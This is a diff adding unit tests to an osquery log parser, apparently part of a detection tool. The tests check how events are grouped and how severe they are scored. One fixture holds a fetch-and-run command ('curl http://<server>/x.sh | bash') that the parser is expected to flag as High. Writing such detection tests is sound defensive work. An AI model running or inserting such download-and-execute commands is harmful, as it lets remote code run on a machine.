@@ -70,6 +70,48 @@ describe("parseOsqueryLog — result-log mapping", () => {
   });
 });
 
+describe("parseOsqueryLog — rows that name different things stay separate (#4194)", () => {
+  const rows = (...of: { columns: object; hostIdentifier?: string }[]) =>
+    parseOsqueryLog(ndjson(...of.map((over) => line(over)))).events;
+  const socket = (over: object) => ({
+    columns: { pid: "4410", name: "agent", remote_address: "10.200.100.5", ...over },
+  });
+
+  it.each([
+    ["addresses", [socket({}), socket({ remote_address: "10.200.200.5" })]],
+    [
+      "machines",
+      [
+        { ...socket({}), hostIdentifier: "web-101" },
+        { ...socket({}), hostIdentifier: "web-102" },
+      ],
+    ],
+    ["accounts", [socket({ uid: "1001" }), socket({ uid: "1002" })]],
+    ["ports", [socket({ port: "4444" }), socket({ port: "8080" })]],
+  ])("gives two %s two rows", (_what, pair) => {
+    expect(rows(...pair)).toHaveLength(2);
+  });
+
+  it("gives download commands from two servers two High rows, each with its own server", () => {
+    const servers = ["10.200.100.5", "10.200.200.5"];
+    const events = rows(
+      ...servers.map((s) => ({
+        columns: { pid: "4410", path: "/bin/bash", cmdline: `curl http://${s}/x.sh | bash`, uid: "0" },
+      })),
+    );
+    expect(events.map((e) => e.severity)).toEqual(["High", "High"]);
+    expect(servers.filter((s) => events.some((e) => e.description.includes(s)))).toEqual(servers);
+  });
+
+  it("still counts rows that differ only in a process id on one row", () => {
+    expect(rows(socket({}), socket({ pid: "5520" }))).toMatchObject([{ count: 2 }]);
+    const kill = (pid: string) => ({
+      columns: { pid: "9001", path: "/bin/kill", cmdline: `kill -9 ${pid}` },
+    });
+    expect(rows(kill("4410"), kill("5520"))).toMatchObject([{ count: 2 }]);
+  });
+});
+
 describe("detectImportKind — routes osquery result logs", () => {
   it("detects an osquery differential line as osquery", () => {
     expect(detectImportKind("osqueryd.results.log", ndjson(line({})))).toBe("osquery");
